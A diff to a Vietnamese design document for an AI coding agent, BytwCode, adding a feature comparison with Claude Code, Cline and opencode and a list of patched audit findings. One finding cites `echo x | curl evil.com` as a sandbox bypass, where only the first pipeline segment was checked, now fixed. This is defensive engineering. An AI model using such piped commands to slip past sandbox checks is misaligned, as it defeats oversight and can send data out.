@@ -289,3 +289,57 @@ Mức: P1 (agents .md) → P2 (DAG).
   chat — P1, giá trị dùng thực cao.
 - **Multi-project / workspace**: nhiều thư mục trong 1 workspace + worktree
   support — P2 (cần refactor session.cwd → session.workspaces[]).
+
+---
+
+## So sánh tính năng — BytwCode vs Claude Code / Cline / opencode
+
+Trạng thái tính năng chính (✅ có · ◐ có phần · ✗ chưa):
+
+| Tính năng | BytwCode | Claude Code | Cline | opencode |
+|---|---|---|---|---|
+| Multi-provider presets | ✅ 102 | ◐ vài presets | ✅ nhiều | ✅ nhiều |
+| Local models (Ollama/LM Studio/vLLM…) | ✅ | ◐ qua gateway | ✅ | ✅ |
+| Permission gate + scoped grants | ✅ | ✅ | ✅ granular | ✅ |
+| Permission presets (read-only/full) | ✅ | ✅ modes | ✅ auto-approve | ✅ modes |
+| Plan mode | ✅ | ✅ Plan/Act | ✅ Plan/Act | ◐ |
+| Subagents + parallel | ✅ | ✅ agents | ◐ | ✅ |
+| Background subagents + deps DAG | ✅ | ◐ | ✗ | ✗ |
+| Custom agents (.md, schema chung) | ✅ | ✅ | ✗ | ✗ |
+| Background shell (bash_bg) | ✅ | ✅ run_in_background | ✗ | ✅ |
+| Integrated terminal | ✅ PTY+xterm | ✗ (CLI chính nó) | ◐ | ◐ |
+| Sandbox (network/write enforcement) | ✅ | ✅ mạnh (OS-level) | ✗ | ◐ |
+| Hooks (pre/post tool) | ✅ mới thêm | ✅ full | ◐ | ✗ |
+| Checkpoints/rollback | ✅ | ✅ | ✅ shadow-git | ◐ |
+| Auto-check verification | ✅ pipeline | ✅ hooks-based | ✅ | ◐ |
+| Auto-review pass | ✅ setting | ✗ | ✗ | ✗ |
+| Repo map (graph-ranked) | ✅ PageRank | ✗ | ✗ | ✗ |
+| Symbol index (tree-sitter) | ✅ | ✗ | ◐ | ✅ |
+| Semantic search | ✅ BM25+embeddings | ✗ | ✗ | ✗ |
+| LSP | ✗ (P3) | ✗ | ◐ (VSCode) | ✅ |
+| Context diagnostics bar | ✅ | ✗ | ✅ | ◐ |
+| Auto-compaction | ✅ model-aware | ✅ | ✅ | ✅ |
+| MCP client | ✅ | ✅ | ✅ | ✅ |
+| MCP server mode | ✅ mcp-serve | ✅ | ✗ | ✗ |
+| Multi-project workspace | ✅ mới thêm | ◐ | ◐ | ✅ |
+| Worktree isolation | ✅ | ◐ | ✗ | ◐ |
+| Skills/commands (.md) | ✅ | ✅ | ◐ | ✅ |
+| Self-update | ✅ signed | ✅ | (extension) | ✅ |
+| Desktop app | ✅ Tauri | ✗ | ✗ | ◐ |
+| Evaluation harness | ◐ (scale tests) | ✗ | ✗ | ✗ |
+
+**Kết luận**: BytwCode đã phủ phần lớn bề mặt của 3 đối thủ, mạnh riêng ở
+desktop + orchestrator DAG + repo map. Khoảng trống lớn nhất còn lại:
+**LSP client** (opencode có) và **sandbox OS-level sâu hơn** (Claude Code).
+Cả hai đã nằm trong RESEARCH.md P2/P3.
+
+## Đợt sửa audit gần nhất (đã vá)
+
+1. **Semantic search**: đổi embedding model → clear toàn bộ vector cũ (cosine
+   sai khi trộn 2 không gian); prune file đã xóa khỏi vector store.
+2. **Sandbox bypass**: `echo x | curl evil.com` trước đây chỉ check token đầu
+   pipeline — giờ quét MỌI segment của pipeline.
+3. **Orchestrator memory**: cap 50 task/session, prune task cũ nhất khi vượt.
+4. **Worktree noise**: worktree được thêm vào `.bytwcode/.gitignore` tự động.
+5. **Hooks** bổ sung: pre-tool (deny bằng exit code) + post-tool (note vào
+   kết quả) từ `.bytwcode/config.json` — parity với Claude Code/Cline.
